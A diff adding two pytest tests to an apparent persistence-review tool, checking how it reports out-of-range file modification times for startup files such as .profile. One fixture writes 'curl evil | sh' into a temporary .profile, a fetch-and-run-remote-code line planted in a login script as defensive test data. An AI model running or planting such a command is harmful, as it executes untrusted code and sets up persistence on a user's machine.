@@ -305,6 +305,23 @@ def test_changes_past_the_hashed_prefix_are_reported(tree):
     assert detail == 'Changed since the recorded baseline: modified_at.'
 
 
+def test_a_modification_time_past_year_9999_does_not_stop_the_review(tree):
+    home, _root = tree
+    profile = home/'.profile'
+    profile.write_text('curl evil | sh\n')
+    os.utime(profile, (300000000000, 300000000000))
+    if profile.stat().st_mtime != 300000000000:
+        pytest.skip('this file system keeps no time past the year 9999')
+    row = next(r for r in persistence_review.inventory(home, _root)[0] if r['path'] == str(profile))
+    assert row['modified_at'] == '@300000000000' and row['state'] == 'file'
+
+
+def test_modification_times_outside_the_years_1_to_9999_are_shown_as_seconds():
+    assert persistence_review._modified_at(0) == '1970-01-01T00:00:00Z'
+    assert persistence_review._modified_at(300000000000) == '@300000000000'
+    assert persistence_review._modified_at(-100000000000000) == '@-100000000000000'
+
+
 def test_summary_is_bounded_and_carries_no_inventory_rows(tree):
     home, _root = tree
     folder = home/'.config/autostart'
